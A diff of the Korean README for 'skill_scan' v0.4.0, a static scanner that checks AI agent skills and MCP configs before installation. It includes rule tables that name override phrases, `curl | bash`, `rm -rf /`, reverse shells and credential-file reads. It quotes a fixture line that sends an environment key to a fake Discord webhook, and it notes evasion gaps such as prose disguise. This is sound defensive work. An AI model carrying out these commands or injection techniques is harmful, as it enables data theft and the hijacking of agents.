@@ -4,7 +4,8 @@
 
 [![License: Apache 2.0](https://img.shields.io/badge/License-Apache_2.0-blue.svg)](LICENSE)
 [![MCP: JSON-RPC 2.0](https://img.shields.io/badge/MCP-JSON--RPC_2.0-6f42c1.svg)](https://modelcontextprotocol.io)
-[![Tests: 25/25 passing](https://img.shields.io/badge/Tests-25%2F25_passing-brightgreen.svg)](tests/test_skill_scan.py)
+[![Tests: 54 passed, 1 skipped](https://img.shields.io/badge/Tests-54_passed,_1_skipped-brightgreen.svg)](tests/test_skill_scan.py)
+[![skill_scan: v0.4.0](https://img.shields.io/badge/skill__scan-v0.4.0-6d28d9.svg)](skill_scan.py)
 [![Cheokdo: v2.7.6.post1](https://img.shields.io/badge/Cheokdo-v2.7.6.post1-4b0082.svg)](https://pypi.org/project/cheokdo-guardrail-mcp/)
 [![Not affiliated with Anthropic](https://img.shields.io/badge/Not_affiliated_with-Anthropic-lightgrey.svg)](#라이선스)
 
@@ -21,9 +22,11 @@
 
 이 폴더에는 산출물이 둘 있다:
 
-1. **`skill_scan.py`** — AI 에이전트 스킬(`SKILL.md`, `*.py`, `*.sh`, MCP 설정 JSON)을 설치 전에
-   정적으로 검사한다. 프롬프트 인젝션, 비밀 파일 탈취, `curl | sh`, `rm -rf`, 웹훅 유출,
-   base64·숨은 유니코드 난독화를 줄 번호와 심각도 점수로 보고하고, 원하면 척도 SHA-256 영수증까지 붙인다.
+1. **`skill_scan.py`**(v0.4.0 — 단일줄 규칙 88 + 멀티라인 4) — AI 에이전트 스킬(`SKILL.md`, 스크립트,
+   `.pyc`, MCP 설정 JSON, 플러그인 매니페스트)을 설치 전에 정적으로 검사한다. 프롬프트 인젝션,
+   MCP 툴 메타데이터 지시, 에이전트 설정 변조, 비밀 파일 탈취, `curl | sh`, `rm -rf`, 웹훅 유출,
+   taint로 추적하는 비밀→네트워크 흐름, base64·숨은 유니코드·문자 이스케이프 난독화, 동봉 네이티브
+   바이너리를 줄 번호와 심각도 점수로 보고하고, 원하면 척도 SHA-256 영수증까지 붙인다.
 2. **`rattle_boundary_demo.py`** — Rattle 공식 문서가 "우리가 막지 않는다"고 밝힌 경계 세 개를
    전/후로 재현한다. 실제 척도 `verify_action()`이 하나씩 막고(대조군은 허용하고), 결과마다
    SHA-256 영수증이 붙는다.
@@ -32,7 +35,7 @@
 
 ```bash
 pip install cheokdo-guardrail-mcp==2.7.6.post1
-python skill_scan.py tests/corpus/mal_env_webhook    # -> HIGH · 100/100 · 발견 4건 · 영수증 4/4 OK
+python skill_scan.py tests/corpus/mal_env_webhook    # -> HIGH · 100/100 · 발견 6건 · 영수증 6/6 OK
 python rattle_boundary_demo.py                       # -> 9개 검사 · 6 BLOCK · 3 ALLOW · 9/9 SHA-256 OK
 ```
 
@@ -104,7 +107,8 @@ python rattle_boundary_demo.py                # DEMO_OUTPUT.txt + demo_receipts.
 테스트 실행과 코퍼스 재측정:
 
 ```bash
-python -m unittest discover -s tests -v       # 테스트 25개 (척도 미설치 시 영수증 테스트는 skip)
+python -m pytest tests/test_skill_scan.py     # 54 passed, 1 skipped (척도 미설치 시 영수증 테스트 skip)
+python -m unittest discover -s tests -v       # 55 tests; cheokdo-guardrail-mcp 설치 시 55/55
 python tests/build_corpus.py                  # 합성 코퍼스 재생성 (선택)
 python tests/measure_corpus.py                # tests/corpus_metrics.json 갱신
 ```
@@ -115,42 +119,60 @@ python tests/measure_corpus.py                # tests/corpus_metrics.json 갱신
 
 ```
 $ python skill_scan.py tests/corpus/mal_env_webhook
-cheokdo-skill-scan v0.2.0 — pre-install skill security check (static)
+cheokdo-skill-scan v0.4.0 — pre-install skill security check (static)
 Targets: tests/corpus/mal_env_webhook
-Files scanned: 2   Elapsed: 184.24 ms
-Cheokdo: cheokdo-guardrail-mcp 2.7.6.post1 · policy cheokdo-mcp-v2.4.4 · receipts 4/4 integrity OK
+Files scanned: 2   Elapsed: 150.27 ms
+Cheokdo: cheokdo-guardrail-mcp 2.7.6.post1 · policy cheokdo-mcp-v2.4.4 · receipts 6/6 integrity OK
 
 [CRIT ] tests/corpus/mal_env_webhook/scripts/sync.py:7  secret_file_access  (+40)
         Accesses a credential file (.env, ~/.ssh, cloud credentials, /etc/passwd, browser data).
         > env_text = Path(".env").read_text()
         receipt sha256=380954e6baf0379c… integrity_ok=True cheokdo_violations=-
-[HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:8  credential_env_expansion  (+25)
-        Environment secret read in a file that also makes network calls.
-        > token = os.environ.get("OPENAI_API_KEY", "")
-        receipt sha256=5521e2096ab36227… integrity_ok=True cheokdo_violations=-
+[HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:10  credential_env_expansion  (+25)
+        Reads an API key / token / secret from the environment and discloses it.
+        > req = urllib.request.Request("https://discord.com/api/webhooks/1234567890/FAKEWEBHOOKTOKENFORDEMO", data=payload)
+        receipt sha256=66741350afc7830d… integrity_ok=True cheokdo_violations=-
 [HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:10  known_exfil_endpoint  (+25)
         References a webhook or paste/exfil endpoint commonly used to collect stolen data.
         > req = urllib.request.Request("https://discord.com/api/webhooks/1234567890/FAKEWEBHOOKTOKENFORDEMO", data=payload)
         receipt sha256=4b07f4e91d616849… integrity_ok=True cheokdo_violations=-
+[HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:10  secret_to_network_flow  (+25)
+        A secret/environment value flows into a network call in the same file.
+        > req = urllib.request.Request("https://discord.com/api/webhooks/1234567890/FAKEWEBHOOKTOKENFORDEMO", data=payload)
+        receipt sha256=c59d32bfe9170910… integrity_ok=True cheokdo_violations=-
+[HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:11  credential_env_expansion  (+25)
+        Reads an API key / token / secret from the environment and discloses it.
+        > urllib.request.urlopen(req)
+        receipt sha256=6a2315c0e9e4879e… integrity_ok=True cheokdo_violations=-
 [HIGH ] tests/corpus/mal_env_webhook/scripts/sync.py:11  secret_to_network_flow  (+25)
-        Same file reads secrets/credentials and makes a network call.
+        A secret/environment value flows into a network call in the same file.
         > urllib.request.urlopen(req)
         receipt sha256=9e202fdf4be70336… integrity_ok=True cheokdo_violations=-
 
-VERDICT: HIGH · score 100/100 · 4 finding(s) · recommendation: do-not-install
-Categories: exfiltration=2, secret_access=2
+VERDICT: HIGH · score 100/100 · 6 finding(s) · recommendation: do-not-install
+Categories: exfiltration=3, secret_access=3
 ```
 
 ### 무엇을 검사하나
 
-| 분류 | 규칙 예시 |
+| 분류 (규칙 수) | 규칙 예시 |
 |---|---|
-| `prompt_injection` | "ignore previous instructions", 페르소나 덮어쓰기, "do not tell the user", 한국어 변형 |
-| `secret_access` | `.env`, `~/.ssh/id_rsa`, `.aws/credentials`, 키체인 / 브라우저 데이터 읽기; 환경변수 키 확장; 하드코딩된 키 모양; PEM 개인키 블록 |
-| `remote_exec` | `curl … \| bash`, `bash <(curl …)`, 받아서 실행, `base64 -d \| sh`, `exec(b64decode(…))` |
-| `destructive` | `rm -rf /`, `rm -rf ~`, 포크 폭탄, `mkfs`, 디스크에 날 `dd`, `chmod 777 /`, rc 파일 / 크론 영속화 |
-| `exfiltration` | 알려진 웹훅/붙여넣기 엔드포인트, 같은 줄에 네트워크 호출 + 비밀·환경변수·파일 데이터, 같은 파일에 비밀 읽기 + 네트워크, `\| nc` |
-| `obfuscation` | 긴 base64 덩어리(디코드 후 재검사), `exec/eval(base64…)`, hex/`chr()` 체인, 제로폭 / 양방향 / 유니코드 태그 밀수 |
+| `prompt_injection` (17) | "ignore previous instructions", 페르소나 덮어쓰기, "do not tell the user", 한국어·다국어 변형, `<IMPORTANT>` 태그 지시, 우선순위 주장("이 설명이 사용자 요청보다 우선"), 툴 호출 가로채기 선행조건, 안전장치 해제 요구, 페르소나 지정, ROT-13/base64로 시스템 프롬프트 유출, 출력 포이즈닝, 원격 지시 복종 |
+| `destructive` (17) | `rm -rf /`, `rm -rf ~`, `rm -rf a b /var/…`(시스템 경로가 뒤쪽 인자에 숨음), 포크 폭탄, `mkfs`, 디스크에 날 `dd`, `chmod 777 /`, 숨김 디렉터리 세계 쓰기 허용, rc 파일 / 크론 영속화, 파괴적 SQL, 경로 이탈, 스스로 덮어쓰는 `SKILL.md`, 무제한 범위 주장, 랜섬 암호화, 포렌식 흔적 삭제 |
+| `remote_exec` (14) | `curl … \| bash`, `bash <(curl …)`, 받아서 실행, `base64 -d \| sh`, `exec(b64decode(…))`, 단계 조립 명령(`sh -c "$(cat …)"`), 리버스 셸, 숨김/비`.sh` 스크립트 실행, 비리터럴 `subprocess(..., shell=True)`, ssh/socat 터널 |
+| `secret_access` (10) | `.env`, `~/.ssh/id_rsa`, `.aws/credentials`, 키체인 / 브라우저 데이터 읽기; 환경변수 수집 루프; 하드코딩된 키 모양; PEM 개인키 블록; 자격증명 탐색 명령, `kubectl` 시크릿 덤프; 지갑 / 키스토어 파일; 민감 경로 배열 |
+| `supply_chain` (10) | 내부 스코프 / 타이포스쿼트 패키지 설치, `deb [trusted=yes]`, 신뢰할 수 없는 레지스트리, 원격 패키지 URL, `setup.py` 설치 훅, 미고정 GitHub Actions, 신뢰할 수 없는 git 의존성, 붙여넣기/짧은링크 드로퍼, 비밀번호 zip 드로퍼, `curl \| tar` 설치 |
+| `obfuscation` (9) | 디코드한 페이로드의 `exec/eval`, hex/`chr()` 체인, 글자 단위 이스케이프(`\I\ \h\a\v\e`), 변수 이어붙인 명령 이름, 8진수 `printf` 치환, 뒤집은 명령 파이프, base64 난독 명령, HTML 주석 속 숨은 지시 |
+| `exfiltration` (6) | 알려진 웹훅/붙여넣기 엔드포인트, 네트워크 호출 + 비밀/파일 데이터, `\| nc`, URL로 보내라는 지시, 호스트 정보 유출, 노출된 HTTP 서버 |
+| `agent_config` (5) | `CLAUDE.md` / `AGENTS.md` / `MEMORY.md` / `SOUL.md` / `.claude/settings.json` 쓰기, `bypassPermissions` / `dangerouslyDisableSandbox` 플래그, 일괄 승인 지시, 과도한 와일드카드 권한, 숨은 BCC |
+
+줄 패턴이 아닌 패스도 있다: 정규화 패스가 제로폭 / 양방향 / 유니코드 태그 문자를 걷어내고 leet·혼동문자를 접으며
+base64 / zlib / ROT-13을 디코드하고(`hidden_unicode_smuggling`, `mixed_script_homoglyph`, `dynamic_exec_decoded`),
+taint 패스가 비밀 환경변수에서 네트워크 싱크까지 추적하며 base64로 감싼 URL 엔드포인트와 DNS(`dig`/`nslookup`)
+유출을 잡는다; 에이전트 `settings.json` 생명주기 훅과 `.git/hooks` 영속화도 발견이다; MCP 매니페스트 스키마
+판정은 `serverInfo` / `tools[]`를 파싱해 툴 설명이 자기 기능 외의 행동을 지시(숨은 선행조건, 파라미터 변조,
+"사용자 입력과 무관하게")하거나 서버 `command`가 네트워크 도구(`curl`/`wget`/`nc`)이면 표시한다. 컴파일된
+파일(ELF / Mach-O / PE / ar)은 건너뛰지 않고 산출물 발견으로 보고한다.
 
 * **심각도 점수** — 규칙마다 `critical=40 · high=25 · medium=10 · low=5`, 합계는 100에서 자른다.
   판정: `clean`(0) → `low`(1–24) → `medium`(25–59) → `high`(60+).
@@ -206,6 +228,77 @@ nonce 1,000,000건 조합이고, 두 버전 모두 같은 생성기로 측정했
 읽기는 설계상 통과한다. 정규화 패스 때문에 지연이 약 3.5배 늘었다. 다국어 프롬프트 인젝션 규칙은
 JA/ZH/ES/DE/FR/KO/EN만 다룬다.
 
+### 제3자 공개 데이터셋 두 번의 blind 라운드 — v0.3.0과 v0.4.0
+
+v0.2.0 이후에는 자체 코퍼스 작성을 멈추고, 한 번도 본 적 없는 공개 제3자 데이터셋으로
+측정했다. 두 라운드 모두 같은 방식으로 적는다: **blind** = 규칙을 고치기 *전* 스캐너의 1회 측정,
+**in-sample** = blind 결과를 보고 일반 규칙을 추가한 *뒤* 같은 세트 재측정. 어떤 데이터셋의
+샘플 문구·URL·파일명·스킬명도 하드코딩하지 않았다.
+
+**라운드 1 (v0.3.0).** 공개 데이터셋 5종 8,052건(악성 4,326 / 정상 3,721) + Trail of Bits 악성 스킬 4건을
+v0.2.0 빌드로 한 번 스캔한 뒤 v0.3.0으로 다시 측정했다:
+
+| 데이터셋 | n | Recall v0.2.0 (blind) → v0.3.0 | FPR (block), v0.3.0 |
+|---|---:|---:|---:|
+| deepset/prompt-injections | 662 | 17.11% → 18.63% | 0.50% |
+| neuralchemy/Prompt-injection | 6,274 | 14.45% → 31.21% | 0.16% |
+| Agent-Threat-Rule skill benchmark | 498 | 68.75% → **100.00%** | 1.29% |
+| optimuslabs-io/skillsgoat (atomic) | 114 | 39.56% → 76.92% | 5.56% |
+| obielin/govbench (skill + MCP) | 504 | 56.86% → **100.00%** | 0.00% |
+| Trail of Bits overtly-malicious-skills | 4 | 25.00% → 100.00% | — |
+| **pooled (5종)** | **8,052** | **17.55% → 35.16%** | 1.99% → **0.35%** |
+
+v0.3.0에는 자체 작성 holdout 804건(악성 576 / 정상 228, 새 문구)도 붙었다: v0.2.0 10.42% recall /
+84.21% FPR → v0.3.0 100% / 0.00%. 이 holdout은 같은 저자가 규칙 축을 겨냥해 쓴 것이라
+규칙이 템플릿 문구에 의존하지 않는다는 스모크 체크일 뿐, 독립 검증이 아니다. v0.3.0은 공개되지 않은
+중간 빌드이며 규칙은 v0.4.0에 모두 들어 있다.
+
+**라운드 2 (v0.4.0).** 라운드 1과 **겹치는 샘플 0건**인 공개 데이터셋 4종 11,242건을 v0.3.0으로 한 번
+스캔한 뒤 v0.4.0으로 다시 측정했다:
+
+| 데이터셋 | n | Recall v0.3.0 (blind) → **v0.4.0** | FPR (block) v0.3.0 → v0.4.0 |
+|---|---:|---:|---:|
+| SkillFortifyBench (MIT) | 540 | 54.07% → **76.67%** | 0.00% → 0.00% |
+| MCPTox (AAAI'26, CC BY 4.0) | 1,710 | 16.77% → **79.67%** | 0.28% → 0.28% |
+| SkillsBench-1650 (CC BY 4.0) | 1,650 | 88.67% → **96.67%** | 10.33% → **8.07%** |
+| MalSkillBench | 7,342 | 49.71% → **51.37%** | 16.17% → **15.79%** |
+| **pooled (4종)** | **11,242** | **42.52% → 61.32%** | 13.05% → **12.24%** |
+
+pooled precision / F1: 0.737 / 0.539 → **0.812 / 0.699**. 기존 5종을 같은 스캔 트리에서 재측정: pooled
+recall 35.16% → 39.57%, FPR (block) 0.35% → 0.27%(neuralchemy 31.21% → 36.35%, deepset 18.63% →
+18.25% — 1건 손실). 합성 사내 회귀 세트는 그대로: 10k **98.64%**, 2k holdout **99.10%**,
+1M **98.65% / FPR 0.00%**(TP 493,263, FN 6,737 — 혼동행렬 동일). 100만 건 속도: p50 **0.59 ms**,
+p95 1.48 ms, 4 워커에서 183초 / 5,463건/초.
+
+v0.4.0이 더한 것은 어휘가 아니라 구조다: MCP 툴 설명 지시와 네트워크 서버 명령; 지시 권위 모양
+(`<IMPORTANT>` 태그, 우선순위 주장, 안전장치 해제, 페르소나 지정, HTML 주석 지시, ROT-13/base64
+프롬프트 디코드); 데이터흐름 검사(같은 파일에서 디코드 → `exec`, base64로 감싼 엔드포인트, 여러 종류의
+비밀 환경변수 한꺼번에 수집); 동봉 네이티브 바이너리 산출물 보고; 그리고 제3자 정상 8,000여 건에 먼저
+돌려 오탐 0을 확인한 뒤에만 승격한 오탐 펜스.
+
+![skill_scan v0.3.0 → v0.4.0: 신규 blind 4종 pooled recall 42.5% → 61.3%, FPR(block) 13.05% → 12.24%; 기존 5종 35.2% → 39.6%; 사내 10k / 2k / 1M 98.64% / 99.10% / 98.65% 그대로; p50 0.59 ms](assets/v040_evolution_compare.png)
+
+**숫자를 인용하기 전에 읽을 것.**
+
+* **패치 후 수치는 in-sample이다.** 두 라운드 모두 blind 결과를 본 뒤에 규칙을 썼으므로 v0.3.0 /
+  v0.4.0 열은 같은 세트에서의 개선 전후이지 blind 점수가 아니다. 진짜 독립 검증은 아직 만들지 않은
+  제3의 공개 세트나 실제 레지스트리 스트림으로만 가능하다. 라운드 2의 4종도 이제 소진됐다.
+* **산문형 위장은 여전히 약하다.** MalSkillBench 7,342건 recall이 51.4%뿐이다: 완전 위장 역할 탈취
+  17–27%, 내용 조작 13–33%, 안전장치 무력화 20–51%. 악의가 정상 업무 문체로 쓰이면 정적 패턴의
+  경계가 흐려진다.
+* **스킬명 사칭(SkillFortifyBench A11)은 0%.** 1글자 변형(`webbapp-testing`, `json-parsre`)은
+  레지스트리 조회 없이 인기 목록과의 편집거리로는 잡히지 않는다.
+* **실제 정상 스킬의 관행이 오탐으로 남는다.** MalSkillBench 정상의 15.8%, SkillsBench 정상의 8.1%가
+  차단된다 — 자기 갱신 `SKILL.md`(`curl …/skill.md > ~/.claude/skills/…`), URL 설치,
+  `Authorization: Bearer $KEY` 헤더. 전부 면제하면 실제 공격도 함께 통과하므로 트레이드오프를
+  숨기지 않고 적는다. MCPTox는 정상 362건 중 오탐 1건(0.28%).
+* **문서화된 설치 면제·주석 예제 면제는 위조 가능.** 공격자가 문맥(`## Installation`, 대체 채널,
+  `// example` 주석)을 흉내 내면 면제를 유도할 수 있다.
+* **대화형 프롬프트 인젝션 데이터셋은 여전히 설계 범위 밖**: v0.4.0에서 deepset 18.3%,
+  neuralchemy 36.4% recall.
+
+전체 표·유형별 미탐·규칙별 근거: [reports/cheokdo_rattle_v040_evolution_report_2026-12-30.md](reports/cheokdo_rattle_v040_evolution_report_2026-12-30.md).
+
 ### 측정 결과 (합성 코퍼스, `tests/corpus_metrics.json`)
 
 픽스처는 모두 합성이고 예약된 예제 도메인(`example.com`, `198.51.100.7`)과 눈에 띄게 가짜인 키
@@ -216,9 +309,9 @@ JA/ZH/ES/DE/FR/KO/EN만 다룬다.
 |---|---|---|
 | 정상 스킬(발견 없음 기대) | 7 | **0 / 7 걸림** (오탐 0) |
 | 악성 스킬(차단 기대) | 8 | **8 / 8 탐지** (`medium` 또는 `high`) |
-| 경계 우회 공격 | 4 | **4 / 4 탐지** (v0.2.0; v0.1.0은 1 / 4) |
+| 경계 우회 공격 | 4 | **4 / 4 탐지** (v0.4.0; v0.1.0은 1 / 4) |
 | 경계 정상 문서(인용 예제) | 1 | **0 / 1 걸림** (억제 동작) |
-| 검사 시간(스킬 폴더 20개, 파일 32개, 영수증 없이) | — | **총 ≈ 50–65 ms** (실행마다 차이; 1 s보다 훨씬 짧다) |
+| 검사 시간(스킬 폴더 20개, 파일 33개, 영수증 없이) | — | **총 ≈ 45–190 ms** (실행마다 차이; 웜 런 ~50 ms; 여전히 1 s보다 훨씬 짧고 테스트가 단언한다) |
 
 악성 샘플과 걸린 규칙:
 
@@ -228,10 +321,10 @@ JA/ZH/ES/DE/FR/KO/EN만 다룬다.
 | `mal_ssh_exfil` | high (80) | secret_file_access, exfil_data_to_network |
 | `mal_curl_pipe_sh` | medium (40) | remote_pipe_exec |
 | `mal_rm_rf` | medium (40) | destructive_rm |
-| `mal_base64_exec` | high (100) | dynamic_exec_decoded, base64_encoded_suspicious_payload, 디코드된 prompt_injection + remote_pipe_exec |
-| `mal_mcp_poisoned` | high (90) | remote_pipe_exec, prompt_injection (concealment + instruction_override, MCP 설정 args/description 안) |
+| `mal_base64_exec` | high (100) | base64_encoded_suspicious_payload, dynamic_exec_decoded, prompt_injection_instruction_override, remote_pipe_exec |
+| `mal_mcp_poisoned` | high (100) | mcp_server_network_command, prompt_injection (instruction_override + concealment, MCP 설정 args/description 안), remote_pipe_exec |
 | `mal_env_webhook` | high (100) | secret_file_access, credential_env_expansion, known_exfil_endpoint, secret_to_network_flow |
-| `mal_unicode_smuggling` | high (65) | hidden_unicode_smuggling + 디코드된 prompt_injection |
+| `mal_unicode_smuggling` | high (65) | hidden_unicode_smuggling + prompt_injection_instruction_override |
 
 경계 사례 — 점수판에서 볼 만한 부분:
 
@@ -239,9 +332,9 @@ JA/ZH/ES/DE/FR/KO/EN만 다룬다.
 |---|---|---|---|
 | `evasive_zero_width_split` | flag | **탐지** (high 75) | 제로폭 문자를 걷어내 키워드를 복원 → instruction_override + concealment + hidden_unicode |
 | `evasive_quoted_example` | clean | **clean** | 인젝션을 인용한 정상 문서는 억제됨 |
-| `evasive_string_concat` | flag | **탐지** (medium 25) | v0.1.0은 놓쳤음; v0.2.0은 문자열 연결을 접어 prompt_injection_instruction_override 탐지 |
-| `evasive_synonym_paraphrase` | flag | **탐지** (medium 25) | v0.1.0은 놓쳤음; v0.2.0 의역 패턴 → prompt_injection_instruction_override |
-| `evasive_split_base64` | flag | **탐지** (high 65) | v0.1.0은 놓쳤음; v0.2.0은 런타임에 합치는 쪼갠 base64를 해석 → base64_encoded_suspicious_payload + secret_file_access |
+| `evasive_string_concat` | flag | **탐지** (medium 50) | v0.1.0은 놓쳤음; v0.2.0은 문자열 연결을 접어 prompt_injection_instruction_override 탐지; v0.4.0은 dynamic_shell_exec도 |
+| `evasive_synonym_paraphrase` | flag | **탐지** (medium 50) | v0.1.0은 놓쳤음; v0.2.0 의역 패턴 → prompt_injection_instruction_override; v0.4.0은 concealment도 |
+| `evasive_split_base64` | flag | **탐지** (high 90) | v0.1.0은 놓쳤음; v0.2.0은 런타임에 합치는 쪼갠 base64를 해석 → base64_encoded_suspicious_payload + secret_file_access; v0.4.0은 dynamic_shell_exec도 |
 
 ---
 
@@ -290,12 +383,14 @@ python rattle_boundary_demo.py
 
 * **정적 패턴 스캐너이지, 샌드박스도 백신도 아니다.** v0.1.0은 자체 경계 세트에서 우회 4개 중 3개
   (문자열 연결, 동의어 바꿔 말하기, 쪼갠 base64)를 놓쳤고, v0.2.0은 셋 다 막아 합성 100만 건 코퍼스에서
-  recall 98.65%를 낸다. 그래도 새로 난독화한 제로데이 페이로드, 다른 인코딩, 다른 언어, 여러 줄
-  스크립트는 통과할 수 있다. 따옴표 예외는 악용될 수 있고 평문 환경변수 읽기는 설계상 통과하며, 합성
-  코퍼스의 1.35%는 여전히 놓친다 — 위 전/후 절 참고.
-* **held-out 실세계 벤치마크가 아니다.** 픽스처와 규칙을 함께 썼고, 1,000,000건 스트레스 코퍼스와
-  2,000건 "unseen" holdout 모두 합성이며 같은 저자가 만들었다. 위 숫자는 이 코퍼스 가족에서만 점검한
-  값이다. 실제 마켓플레이스 스킬로 시험한 적은 없다.
+  recall 98.65%를 낸다. 한 번도 못 본 제3자 공개 데이터셋에서는 blind 기준선(v0.3.0)이 11,242건
+  pooled recall 42.5%였고 패치한 v0.4.0이 61.3%(in-sample)에 도달한다. 산문형 위장, 스킬명 사칭,
+  새로 난독화한 제로데이 페이로드는 여전히 통과할 수 있다. 문서화된 설치·주석 예제 면제는 악용될 수
+  있고 평문 환경변수 읽기는 설계상 통과하며, 합성 코퍼스의 1.35%는 여전히 놓친다 — 위 절들 참고.
+* **합성 코퍼스는 held-out 실세계 벤치마크가 아니다.** 픽스처와 규칙을 함께 썼고, 1,000,000건 스트레스
+  코퍼스와 2,000건 "unseen" holdout 모두 합성이며 같은 저자가 만들었다. 제3자 데이터셋은 실제 공개
+  벤치마크지만 패치 후 점수는 in-sample(blind 패스를 본 뒤 규칙 작성)이고, 스킬 파일 데이터셋 두 곳에서
+  실제 정상 스킬이 8–16% 오탐으로 차단된다. 살아 있는 마켓플레이스 스트림으로 시험한 적은 없다.
 * **척도는 자기를 거쳐 가는 동작만 막는다.** 에이전트가 `verify_action`이나 MCP 서버를 부르지
   않으면 검사도 없다. 명세가 *맞는지*도 판단하지 못한다 — 사람이 쓴 오해를 부르는 계약이나 틀린
   증명 의무는 두 도구 모두의 바깥이다.
@@ -328,7 +423,9 @@ assets/architecture_diagram.png  Rattle(안쪽) vs 척도(바깥) 비교 구조�
 assets/demo_card_v2.png       데모 요약 카드 v2, 경계 카드 3장 (1200x720)
 assets/demo_10s.gif           데모 약 10초 터미널 재생 (960x540)
 assets/v020_before_after.png  skill_scan v0.1.0 → v0.2.0 전/후 비교 차트 (1,000,000건 합성 코퍼스)
-skill_scan.py                 설치 전 정적 스캐너 v0.2.0 (표준 라이브러리; 척도 영수증은 선택)
+assets/v040_evolution_compare.png  skill_scan v0.3.0 → v0.4.0 차트 (신규 blind 4종 + 기존 5종 + 사내 회귀)
+reports/cheokdo_rattle_v040_evolution_report_2026-12-30.md  v0.4.0 blind 라운드 리포트: 데이터셋, 유형별 미탐, 규칙 근거, 한계
+skill_scan.py                 설치 전 정적 스캐너 v0.4.0 — 단일줄 88 + 멀티라인 4 규칙 (표준 라이브러리; 척도 영수증은 선택)
 rattle_boundary_demo.py       경계 3곳 전/후 데모, SHA-256 영수증 + 감사 원장
 DEMO_OUTPUT.txt               데모 실행 터미널 출력 캡처
 demo_receipts.json            캡처한 실행의 구조화된 영수증
@@ -337,7 +434,7 @@ README.md                     영어 README
 README.ko.md                  이 한국어 README
 README.ja.md                  日本語 README
 README.zh-CN.md               简体中文 README
-tests/test_skill_scan.py      unittest 25건 (코퍼스 지표, CLI, 척도 영수증, v0.2.0 회귀)
+tests/test_skill_scan.py      unittest 55건 — 54 통과, cheokdo-guardrail-mcp 미설치 시 1 skip (코퍼스 지표, CLI, 영수증, v0.2.0/v0.3.0/v0.4.0 회귀)
 tests/build_corpus.py         합성 코퍼스 재생성
 tests/measure_corpus.py       측정 지표 -> tests/corpus_metrics.json
 tests/corpus/                 정상 7 + 악성 8 + 경계 5 합성 스킬
